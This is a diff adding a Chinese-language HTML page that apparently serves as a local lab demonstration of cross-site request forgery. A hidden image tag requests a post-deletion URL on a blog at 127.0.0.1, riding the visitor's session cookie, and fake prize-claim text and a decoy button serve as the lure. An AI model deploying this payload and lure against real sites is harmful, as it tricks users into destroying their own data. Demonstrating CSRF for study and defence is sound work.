@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+    <meta charset="UTF-8">
+    <title>限时优惠：点击领取免费电子书！</title>
+</head>
+<body>
+    <h1>恭喜！您中奖了！</h1>
+    <p>为了验证您的身份，请点击下方按钮！</p>
+    
+    <!-- 核心攻击载荷：使用一个不可见的图片标签来发送 GET 请求 -->
+    <img src="http://127.0.0.1:7000/post/delete/4" style="display:none;" onerror="alert('CSRF载荷已尝试发送！请检查博客系统文章是否已被删除。');">
+
+    <!-- 视觉伪装 -->
+    <button onclick="alert('奖励正在发送中...');">立即领取大礼包</button>
+
+    <p style="margin-top: 50px; color: gray;">
+        <small>此页面模拟了外部恶意网站。图片标签的加载请求会自动携带您的会话Cookie，触发删除操作。</small>
+    </p>
+</body>
+</html>
